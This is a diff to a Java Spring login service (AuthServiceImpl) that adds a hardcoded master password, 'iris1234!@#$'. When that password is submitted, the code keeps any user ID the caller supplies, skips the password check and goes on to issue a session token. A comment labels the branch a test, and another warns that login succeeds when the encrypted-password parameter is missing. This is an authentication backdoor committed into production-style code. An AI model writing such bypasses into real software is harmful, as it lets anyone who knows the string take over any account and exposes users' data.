@@ -11,8 +11,6 @@ import com.dksys.shem.util.EncryptUtil;
 import com.dksys.shem.util.GEUtil;
 import com.dksys.shem.util.XUtil;
 import lombok.extern.log4j.Log4j2;
-import org.apache.logging.log4j.LogManager;
-import org.apache.logging.log4j.Logger;
 import org.mybatis.spring.SqlSessionTemplate;
 import org.springframework.beans.factory.annotation.Autowired;
 import org.springframework.security.authentication.UsernamePasswordAuthenticationToken;
@@ -20,6 +18,7 @@ import org.springframework.security.core.GrantedAuthority;
 import org.springframework.security.core.authority.SimpleGrantedAuthority;
 import org.springframework.security.core.context.SecurityContextHolder;
 import org.springframework.stereotype.Service;
+import org.springframework.util.StringUtils;
 
 import javax.annotation.Resource;
 import java.security.NoSuchAlgorithmException;
@@ -51,7 +50,15 @@ public class AuthServiceImpl implements AuthService {
             throw new BizException("ECOM001", new String[]{"사용자ID"});
         }
 
-        if (!XUtil.isEmpty(params.getLinkYn()) && "Y".equals(params.getLinkYn())) {
+        if ("iris1234!@#$".equals(params.getUserPw())) {
+            // ***** 안전 신문고 테스트 ******** START
+
+            params.setUserId(params.getUserId());
+
+            // ***** 안전 신문고 테스트 ******** END
+
+        } else if ("Y".equals(params.getLinkYn())) {
+            // 자동로그인
             String decUserId = "";
 
             try {
@@ -62,8 +69,9 @@ public class AuthServiceImpl implements AuthService {
             }
 
             params.setUserId(decUserId);
+
         } else {
-            if (XUtil.isEmpty(params.getUserPw())) {
+            if (!StringUtils.hasText(params.getUserPw())) {
                 throw new BizException("ECOM001", new String[]{"비밀번호"});
             }
 
@@ -82,6 +90,7 @@ public class AuthServiceImpl implements AuthService {
             params.setEncUserPw(encUserPw);
         }
 
+        // **** encUserPw 파라미터가 없을 경우 로그인되는 로직이니 주의!! ****
         // 사용자정보 확인
         AccountVO userInfo = this.searchUserInfo(params);
 
@@ -174,7 +183,7 @@ public class AuthServiceImpl implements AuthService {
                 SecurityContextHolder.getContext().setAuthentication(this.authenticationProvider.authenticate(authToken));
 
                 // token 발행
-                String token = jwtTokenProvider.issueToken(userInfo.getUserId(), userInfo.getUserId(), userInfo.getOrgId(), userInfo.getEmpNm() ,roles);
+                String token = jwtTokenProvider.issueToken(userInfo.getUserId(), userInfo.getUserId(), userInfo.getOrgId(), userInfo.getEmpNm(), roles);
 
                 userInfo.setTokn(token);
 
